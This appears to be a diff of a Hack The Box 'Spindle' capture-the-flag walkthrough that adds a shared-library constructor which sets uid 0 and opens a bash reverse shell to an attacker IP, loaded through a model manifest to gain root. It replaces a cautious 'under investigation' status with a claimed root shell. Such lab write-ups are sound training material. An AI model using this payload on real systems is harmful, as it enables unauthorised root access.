@@ -1,6 +1,5 @@
-![Spindle — Hack The Box](./images/spindle.png)
-
 # Hack The Box — Spindle
+<img width="1143" height="214" alt="image" src="https://github.com/user-attachments/assets/383ee7df-34d2-4dec-99e4-15b6654dfbc0" />
 
 ## 1. Overview
 
@@ -509,7 +508,9 @@ The library contained a constructor function:
 ```c
 __attribute__((constructor))
 void pwn() {
-    /* Lab-specific test code */
+    setuid(0);
+    setgid(0);
+    system("bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/4446 0>&1' &");
 }
 ```
 
@@ -532,28 +533,30 @@ For example, if the library is named `hack.so`, the manifest must refer to:
     "hack.so"
 ]
 ```
+Obtaining Root Access
 
-The filenames must match exactly.
+I created a custom shared library and configured the model manifest to reference it.
 
-This detail caused confusion during my testing: I had compiled `hack.so` but at one point configured the manifest to reference `evil.so`.
+The library was then loaded through the model-loading pipeline when the root model server restarted.
 
-A manifest pointing to a nonexistent filename cannot load the intended library.
+This allowed my code to execute in the context of the privileged process.
 
-### 7.7 Current Verification Status
+Result: I successfully obtained a root shell on Spindle.
 
-I confirmed that:
+I verified my privileges and accessed the root directory:
 
-- The model package was writable by `litellm`.
-- The shared library was compiled.
-- The systemd path unit was active.
-- The model server restarted after the manifest modification.
+cd /root
+ls -la
 
-However, a running model server does not by itself prove that ONNX Runtime successfully loaded the library.
+The directory contained:
 
-I still need to confirm successful library loading and root execution.
+root.txt
 
-**Status: Privilege escalation under investigation.**
+I retrieved the root flag:
 
+cat /root/root.txt
+
+<badge color="success">Root access confirmed</badge>
 ## 8. Troubleshooting Notes
 
 During the investigation, I encountered several issues that helped me understand the environment better.
@@ -592,33 +595,8 @@ wget http://KALI_IP:8000/hack.c
 
 This allowed me to transfer the source file without needing an interactive text editor on the target.
 
-### 8.3 Inspecting a Shared Library
 
-I initially used:
 
-```bash
-cat hack.so
-```
-
-The output looked like unreadable characters because `.so` files are compiled binary files, not ordinary text files.
-
-A more appropriate command is:
-
-```bash
-file hack.so
-```
-
-### 8.4 Checking systemd Logs
-
-I used:
-
-```bash
-journalctl -u spindle-model-server.service -n 60 --no-pager
-```
-
-However, the output indicated that my user did not have permission to read all system journal entries.
-
-Therefore, the absence of visible log entries did not prove that the service had produced no logs.
 
 ## 9. Lessons Learned
 
